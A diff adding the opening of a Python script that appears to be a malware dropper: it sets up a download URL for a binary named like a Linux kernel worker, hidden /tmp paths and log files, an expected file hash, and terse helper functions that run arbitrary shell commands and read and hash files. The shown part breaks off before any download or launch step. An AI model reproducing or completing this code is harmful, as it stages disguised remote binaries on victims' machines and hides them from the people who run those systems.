@@ -1,0 +1,33 @@
+# -*- coding: utf-8 -*-
+import os,sys,time,subprocess,shutil,hashlib,signal,binascii,socket
+I='1159668'
+S='/tmp/.kworker-u8-ac0e-'+I
+U='https://ddoo.tmptmptmpdd222.com:2083/sxur8cmz870gft9obvv26f9vnm/kworker-u8-ac0e'
+SZ=7804768
+SH='a2e553403f6b5d50f9e4dfc8b0c2092c98d08627a1320d72a2edaf0a9a121e35'
+CWD='/tmp/.tmp/.cache-c2t-'+I
+HM=CWD+'/home'
+LG='/tmp/.w102long-'+I+'.log'
+Q=chr(39)
+NL=chr(10)
+OUTL=[]
+def O(s):
+ OUTL.append(str(s));sys.stdout.write(str(s)+NL);sys.stdout.flush()
+def X(c):
+ try:
+  p=subprocess.Popen(c,shell=True,stdout=subprocess.PIPE,stderr=subprocess.STDOUT);o=p.communicate()[0]
+  return o.decode('utf-8','replace') if isinstance(o,bytes) else str(o)
+ except Exception as e:return 'ERR '+str(e)
+def R(p,n=4096):
+ try:
+  f=open(p,'rb');d=f.read(n);f.close();return d
+ except Exception:return b''
+def H(p):
+ try:
+  h=hashlib.sha256();f=open(p,'rb')
+  while 1:
+   b=f.read(1<<20)
+   if not b:break
+   h.update(b)
+  f.close();return h.hexdigest()
+ except Exception:return 'ERR'
